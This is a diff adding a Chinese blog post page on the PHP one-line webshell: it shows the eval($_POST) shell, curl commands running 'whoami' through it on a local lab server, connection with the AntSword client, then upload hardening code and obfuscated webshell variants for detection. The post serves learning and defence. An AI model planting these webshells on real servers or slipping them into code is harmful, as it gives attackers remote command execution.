@@ -1,0 +1,362 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-root="../" data-theme="dark" data-theme-mode="auto">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志</title>
+<meta name="description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta name="author" content="Phantom">
+<meta name="color-scheme" content="dark light">
+<meta name="theme-color" content="#0B0B0D" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#F1F0EC" media="(prefers-color-scheme: light)">
+<link rel="canonical" href="https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html">
+
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="PHANTOM 怪盗日志">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:title" content="一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志">
+<meta property="og:description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta property="og:url" content="https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html">
+<meta property="og:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="PHANTOM 怪盗日志">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志">
+<meta name="twitter:description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta name="twitter:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="article:published_time" content="2026-11-26T00:00:00+08:00">
+<meta property="article:modified_time" content="2026-11-26T00:00:00+08:00">
+<meta property="article:section" content="渗透测试">
+<meta property="article:tag" content="一句话木马">
+<meta property="article:tag" content="蚁剑">
+<meta property="article:tag" content="文件上传">
+<meta property="article:tag" content="后渗透">
+
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="../assets/img/icon-192.png">
+<link rel="manifest" href="../manifest.webmanifest">
+<link rel="alternate" type="application/rss+xml" title="PHANTOM 怪盗日志" href="../feed.xml">
+<link rel="alternate" type="application/feed+json" title="PHANTOM 怪盗日志" href="../feed.json">
+<link rel="preload" href="../assets/fonts/anton-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/p5r.css">
+<script>
+/* 首屏状态：在样式生效前定好主题/字号/动效，避免闪一下。
+   注意：预渲染（Speculation Rules）时 storage 可能不可用，全部包在 try 里。 */
+(function(){var h=document.documentElement;try{
+  if(document.prerendering)h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-loaded'))h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-wipe')==='out')h.classList.add('wipe-on');
+  var t=localStorage.getItem('p5-theme')||'auto';
+  var light=window.matchMedia('(prefers-color-scheme: light)').matches;
+  h.setAttribute('data-theme', t==='auto' ? (light?'paper':'dark') : t);
+  h.setAttribute('data-theme-mode', t);
+  var fs=localStorage.getItem('p5-fs'); if(fs)h.style.setProperty('--fs-scale', fs);
+  if(localStorage.getItem('p5-motion')==='0')h.setAttribute('data-motion','off');
+}catch(e){}})();
+</script>
+<script type="speculationrules">
+{
+  "prefetch": [
+    {
+      "where": {
+        "and": [
+          { "href_matches": "/*" },
+          { "not": { "href_matches": "/*\\?*" } },
+          { "not": { "selector_matches": "a[target=_blank]" } },
+          { "not": { "selector_matches": "[rel~=nofollow]" } }
+        ]
+      },
+      "eagerness": "moderate"
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "BlogPosting",
+      "@id": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html#post",
+      "headline": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
+      "name": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
+      "description": "文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。",
+      "inLanguage": "zh-CN",
+      "datePublished": "2026-11-26",
+      "dateModified": "2026-11-26",
+      "url": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html",
+      "mainEntityOfPage": {
+        "@type": "WebPage",
+        "@id": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html"
+      },
+      "author": {
+        "@type": "Person",
+        "name": "Phantom",
+        "url": "https://phantom726.github.io/"
+      },
+      "publisher": {
+        "@type": "Person",
+        "name": "Phantom"
+      },
+      "articleSection": "渗透测试",
+      "keywords": "一句话木马, 蚁剑, 文件上传, 后渗透",
+      "wordCount": 641,
+      "timeRequired": "PT2M",
+      "image": "https://phantom726.github.io/assets/img/og.png"
+    },
+    {
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {
+          "@type": "ListItem",
+          "position": 1,
+          "name": "首页",
+          "item": "https://phantom726.github.io/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 2,
+          "name": "学习日志",
+          "item": "https://phantom726.github.io/archive.html"
+        },
+        {
+          "@type": "ListItem",
+          "position": 3,
+          "name": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
+          "item": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html"
+        }
+      ]
+    }
+  ]
+}
+</script>
+</head>
+<body data-page="post">
+
+<a class="skip" href="#main">跳到正文</a>
+
+<div class="grain" aria-hidden="true"></div>
+<div class="vignette" aria-hidden="true"></div>
+
+<header class="nav" id="nav">
+  <a class="nav__brand" href="../index.html">
+    <span class="nav__mark" aria-hidden="true">P</span>
+    <span class="nav__name">PHANTOM<em>怪盗日志 · TAKE YOUR HEART</em></span>
+  </a>
+  <nav class="nav__menu" id="navMenu" aria-label="主导航">
+    <a href="../index.html">首页<span>HOME</span></a>
+    <a href="../archive.html">学习日志<span>LOGBOOK</span></a>
+    <a href="../tags.html">标签<span>TAGS</span></a>
+    <a href="../about.html">关于<span>ABOUT</span></a>
+  </nav>
+  <div class="nav__side">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索文章（快捷键 /）" title="搜索　／">
+      <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+    </button>
+    <button class="icon-btn icon-btn--text" id="settingsBtn" type="button"
+            popovertarget="settings" aria-label="阅读与外观设置" title="阅读与外观">
+      <span aria-hidden="true">Aa</span>
+    </button>
+    <button class="icon-btn nav__burger" id="burger" type="button" aria-label="展开菜单" aria-expanded="false" aria-controls="navMenu">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" aria-hidden="true"><path d="M3 6h18M3 12h18M3 18h18"/></svg>
+    </button>
+  </div>
+</header>
+
+<main id="main">
+<div class="progress" aria-hidden="true"><div class="progress__bar" id="progressBar"></div></div>
+  <!-- 文章页骨架。外壳（导航 / 页脚 / 面板 / 脚本）在 tools/shell.tpl.html -->
+  <article class="post" data-read="fresh">
+    <header class="post-hero">
+      <div class="wrap post-hero__inner">
+        <nav class="crumb" aria-label="面包屑">
+          <a href="../index.html">首页</a><i>/</i>
+          <a href="../archive.html">学习日志</a><i>/</i>
+          <span>渗透测试</span>
+        </nav>
+        <h1 class="post-title">一句话木马和蚁剑：拿到上传点之后怎么把权限稳住</h1>
+        <div class="post-meta">
+          <time datetime="2026-11-26">DATE&nbsp;<b>2026-11-26</b></time>
+          
+          <span>641 字 · 约 2 分钟读完</span>
+          <span>FILE&nbsp;<b>2026-11-26-webshell-antsword.md</b></span>
+        </div>
+      </div>
+    </header>
+
+    <div class="wrap post-body">
+      <div class="prose"><p>上传点打通之后，如果只是弹个 <code>alert</code>，说明不了太多问题。把 payload 换成一句话木马，再用客户端接上去，才叫真正拿到了这个目录的读写和执行。</p>
+<h2 id="一一句话木马长什么样">一、一句话木马长什么样<a class="h-anchor" href="#一一句话木马长什么样" aria-label="复制这一节的链接" data-anchor="一一句话木马长什么样"></a></h2>
+<p>php 的一句话木马核心只有一行：</p>
+<div class="code" data-lang="PHP" data-lines="1">
+<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> @<span class="hljs-keyword">eval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&quot;pass&quot;</span>]); <span class="hljs-meta">?&gt;</span></code></pre></div>
+<p>拆开看三个部分：<code>$_POST[&quot;pass&quot;]</code> 接收名为 <code>pass</code> 的参数，<code>eval</code> 把参数内容当 PHP 代码执行，<code>@</code> 压掉报错。所以发一个 POST，<code>pass</code> 里写什么，服务器就执行什么。</p>
+<p>它小到可以塞进图片的注释段、塞进 <code>Content-Type</code> 伪装过的文件里，这就是它流行的原因。</p>
+<h2 id="二先手动验证它能不能跑">二、先手动验证它能不能跑<a class="h-anchor" href="#二先手动验证它能不能跑" aria-label="复制这一节的链接" data-anchor="二先手动验证它能不能跑"></a></h2>
+<p>别急着开客户端，先用 curl 确认木马活着。写成 <code>php -S</code> 起的站点根目录下的 <code>shell.php</code>：</p>
+<div class="code" data-lang="BASH" data-lines="1">
+<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=echo 7*7;&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
+<p>返回 <code>49</code>，说明 PHP 代码被解析执行了。再要一个身份：</p>
+<div class="code" data-lang="BASH" data-lines="1">
+<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=system(&#x27;whoami&#x27;);&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
+<p>返回 <code>phantom\phantom</code>，即 Web 服务的运行账号。到这一步，后面所有操作都是锦上添花。</p>
+<h2 id="三用蚁剑接上去">三、用蚁剑接上去<a class="h-anchor" href="#三用蚁剑接上去" aria-label="复制这一节的链接" data-anchor="三用蚁剑接上去"></a></h2>
+<p>蚁剑（AntSword）是个图形化的 webshell 客户端，把「发 POST、取回显、解析成文件列表」这套活封装成了界面。填 URL、填参数名 <code>pass</code>、编码器选默认，双击就连上了。</p>
+<p><img src="../assets/img/lab/antsword-filemanager.png" alt=""></p>
+<p>左侧是目录树，右侧是文件列表，路径框里能直接跳转。上面这一屏就是连上 <code>shell.php</code> 之后看到的目标目录，<code>shell.php</code> 自己也在列表里。</p>
+<p>能做的操作都在右键菜单里：下载、上传、编辑、改权限、改时间戳，还有「在此处打开终端」——那是把命令执行包成了 cmd 的样子，<code>whoami</code>、<code>ipconfig</code> 都能直接敲。</p>
+<h2 id="四它为什么防不住">四、它为什么防不住<a class="h-anchor" href="#四它为什么防不住" aria-label="复制这一节的链接" data-anchor="四它为什么防不住"></a></h2>
+<p>三个原因叠在一起：</p>
+<ol>
+<li>上传点只看 <code>Content-Type</code> 或者只看扩展名，改个字段就绕过去了；</li>
+<li>上传目录允许解析 PHP，文件落进去就是一个可执行的入口；</li>
+<li>文件名可控，攻击者想叫 <code>shell.php</code> 就叫 <code>shell.php</code>，不用猜路径。</li>
+</ol>
+<h2 id="五防守方该改哪里">五、防守方该改哪里<a class="h-anchor" href="#五防守方该改哪里" aria-label="复制这一节的链接" data-anchor="五防守方该改哪里"></a></h2>
+<p>按性价比排：</p>
+<div class="code" data-lang="PHP" data-lines="10">
+<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">10 行</span></div>
+<pre><code class="hljs language-php"><span class="hljs-comment">// 1. 扩展名白名单，不信 Content-Type</span>
+<span class="hljs-variable">$allow</span> = [<span class="hljs-string">&#x27;jpg&#x27;</span>, <span class="hljs-string">&#x27;png&#x27;</span>, <span class="hljs-string">&#x27;gif&#x27;</span>];
+<span class="hljs-variable">$ext</span> = <span class="hljs-title function_ invoke__">strtolower</span>(<span class="hljs-title function_ invoke__">pathinfo</span>(<span class="hljs-variable">$_FILES</span>[<span class="hljs-string">&#x27;f&#x27;</span>][<span class="hljs-string">&#x27;name&#x27;</span>], PATHINFO_EXTENSION));
+<span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">in_array</span>(<span class="hljs-variable">$ext</span>, <span class="hljs-variable">$allow</span>, <span class="hljs-literal">true</span>)) { <span class="hljs-keyword">exit</span>(<span class="hljs-string">&#x27;bad type&#x27;</span>); }
+
+<span class="hljs-comment">// 2. 重命名，别让攻击者决定文件名</span>
+<span class="hljs-variable">$name</span> = <span class="hljs-title function_ invoke__">bin2hex</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">8</span>)) . <span class="hljs-string">&#x27;.&#x27;</span> . <span class="hljs-variable">$ext</span>;
+
+<span class="hljs-comment">// 3. 落盘目录禁止执行（nginx）</span>
+<span class="hljs-comment">// location ^~ /uploads/ { location ~ \.php$ { deny all; } }</span></code></pre></div>
+<p>再加一条：<code>disable_functions</code> 里把 <code>system</code>、<code>exec</code>、<code>passthru</code>、<code>eval</code> 相关的都关掉（<code>eval</code> 不是函数关不掉，得靠 <code>disable_classes</code> 和 open_basedir）。真要做到「一句话木马进来也跑不动」，靠的是 <code>open_basedir</code> 限制目录 + 上传目录不可执行，而不是查关键字。</p>
+<h2 id="六顺手记一条检测思路">六、顺手记一条检测思路<a class="h-anchor" href="#六顺手记一条检测思路" aria-label="复制这一节的链接" data-anchor="六顺手记一条检测思路"></a></h2>
+<p>防守方查 webshell，别只查 <code>eval($_POST</code>。一句话木马可以变形：</p>
+<div class="code" data-lang="PHP" data-lines="2">
+<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">2 行</span></div>
+<pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> <span class="hljs-variable">$a</span> = <span class="hljs-string">&quot;ass&quot;</span>; <span class="hljs-variable">$b</span> = <span class="hljs-string">&quot;ert&quot;</span>; @<span class="hljs-variable">$a</span>(<span class="hljs-variable">$b</span>)(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;x&#x27;</span>]); <span class="hljs-meta">?&gt;</span>
+<span class="hljs-meta">&lt;?php</span> <span class="hljs-title function_ invoke__">call_user_func</span>(<span class="hljs-string">&#x27;assert&#x27;</span>, <span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;x&#x27;</span>]); <span class="hljs-meta">?&gt;</span></code></pre></div>
+<p>所以规则要盯的是行为：<code>$_POST</code> 的值进入了执行类函数、上传目录里出现了 PHP 文件、同一个 IP 对同一个 PHP 文件高频 POST 且参数名固定。这三条比特征码稳。</p>
+</div>
+      <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#一一句话木马长什么样" data-t="一一句话木马长什么样">一、一句话木马长什么样</a></li><li class="lv2"><a href="#二先手动验证它能不能跑" data-t="二先手动验证它能不能跑">二、先手动验证它能不能跑</a></li><li class="lv2"><a href="#三用蚁剑接上去" data-t="三用蚁剑接上去">三、用蚁剑接上去</a></li><li class="lv2"><a href="#四它为什么防不住" data-t="四它为什么防不住">四、它为什么防不住</a></li><li class="lv2"><a href="#五防守方该改哪里" data-t="五防守方该改哪里">五、防守方该改哪里</a></li><li class="lv2"><a href="#六顺手记一条检测思路" data-t="六顺手记一条检测思路">六、顺手记一条检测思路</a></li></ul></aside>
+    </div>
+  </article>
+
+  <div class="wrap">
+    <div class="post-foot">
+      <div class="post-foot__tags"><span class="tag"><span>#一句话木马</span></span><span class="tag"><span>#蚁剑</span></span><span class="tag"><span>#文件上传</span></span><span class="tag"><span>#后渗透</span></span></div>
+      <nav class="pager" aria-label="上下篇"><a class="is-prev" href="2026-11-27-curl-basics.html"><span class="pager__dir">← NEWER</span><span class="pager__t">curl 常用姿势：我平时真会敲的那几条</span></a><a class="is-next" href="2026-11-25-pikachu-walkthrough.html"><span class="pager__dir">OLDER →</span><span class="pager__t">皮卡丘靶场：十二个漏洞的成因、复现和改法</span></a></nav>
+    </div>
+  </div>
+
+  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-25-pikachu-walkthrough.html"><span class="related__cat">渗透测试</span><span class="related__title">皮卡丘靶场：十二个漏洞的成因、复现和改法</span><span class="related__meta">2026.11.25 · 3 min</span></a><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a><a class="related__item" href="2026-11-28-zoomeye-recon.html"><span class="related__cat">渗透测试</span><span class="related__title">ZoomEye 和子域名收集：先有一张资产地图，再谈打哪</span><span class="related__meta">2026.11.28 · 3 min</span></a></div></div></section>
+
+</main>
+
+<footer class="foot">
+  <div class="wrap foot__inner">
+    <div class="foot__big">PHANTOM<br>THIEF LOG</div>
+    <div class="foot__links">
+      <a href="../index.html">首页</a>
+      <a href="../archive.html">学习日志</a>
+      <a href="../tags.html">标签</a>
+      <a href="../about.html">关于</a>
+      <a href="../feed.xml">RSS</a>
+      <a href="https://github.com/phantom726" target="_blank" rel="noopener">GitHub</a>
+    </div>
+    <div class="foot__copy">
+      <span>© 2026 <b>PHANTOM</b> · TAKE YOUR HEART</span>
+      <span><a href="../sitemap.xml">SITEMAP</a> · <a href="../feed.json">JSON FEED</a></span>
+    </div>
+  </div>
+</footer>
+
+<button class="to-top" id="toTop" type="button" aria-label="返回顶部"><span>TOP</span></button>
+
+<!-- ============ 阅读与外观（原生 Popover） ============ -->
+<div class="panel" id="settings" popover>
+  <div class="panel__hd">READING SETUP<em>阅读与外观</em></div>
+
+  <div class="panel__row">
+    <span class="panel__lb">外观</span>
+    <div class="seg" role="group" aria-label="外观模式">
+      <button type="button" data-theme-opt="auto">跟随系统</button>
+      <button type="button" data-theme-opt="dark">深色</button>
+      <button type="button" data-theme-opt="paper">纸白</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">正文字号</span>
+    <div class="seg">
+      <button type="button" data-fs="-1" aria-label="缩小字号">A−</button>
+      <button type="button" data-fs="0" aria-label="恢复默认字号">100%</button>
+      <button type="button" data-fs="1" aria-label="放大字号">A+</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">动效</span>
+    <div class="seg">
+      <button type="button" data-motion-opt="on">全开</button>
+      <button type="button" data-motion-opt="off">减少</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">界面音效</span>
+    <div class="seg">
+      <button type="button" data-sfx-opt="off">关</button>
+      <button type="button" data-sfx-opt="on">开</button>
+    </div>
+  </div>
+
+  <p class="panel__tip">设置存在本机浏览器里，不会上传。按 <kbd>Esc</kbd> 关闭。</p>
+</div>
+
+<!-- ============ 命令面板（原生 dialog，自带焦点管理） ============ -->
+<dialog class="palette" id="palette" aria-label="搜索与快捷命令">
+  <div class="palette__box">
+    <div class="palette__hd">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+      <input id="paletteInput" type="text" placeholder="搜索文章，或输入命令…"
+             autocomplete="off" autocorrect="off" spellcheck="false"
+             role="combobox" aria-expanded="true" aria-controls="paletteList" aria-autocomplete="list">
+      <span class="palette__kbd">ESC</span>
+    </div>
+    <ul class="palette__list" id="paletteList" role="listbox" aria-label="结果"></ul>
+    <div class="palette__ft">
+      <span><kbd>↑</kbd><kbd>↓</kbd> 选择</span>
+      <span><kbd>↵</kbd> 打开</span>
+      <span><kbd>/</kbd> 唤起</span>
+      <span id="paletteCount"></span>
+    </div>
+  </div>
+</dialog>
+<p class="sr-only" id="live" aria-live="polite"></p>
+
+<!-- 转场擦除：仅在不支持原生 View Transitions 的浏览器里启用 -->
+<div class="wipe" id="wipe" aria-hidden="true">
+  <div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div>
+  <div class="wipe__stamp"><span>PHANTOM</span></div>
+</div>
+
+<div class="loader" id="loader">
+  <div class="loader__inner">
+    <div class="loader__bar"><div class="loader__fill"></div></div>
+    <div class="loader__t">NOW <i>LOADING</i></div>
+    <div class="loader__s">PHANTOM THIEF LOG</div>
+  </div>
+</div>
+<noscript><style>
+  .loader{display:none!important}
+  .reveal,.pop,.p5-menu__item,.card-hero{opacity:1!important;transform:none!important}
+  .palette,.panel{display:none!important}
+</style></noscript>
+
+<script src="../assets/js/config.js" defer></script>
+<script src="../assets/js/posts-data.js" defer></script>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
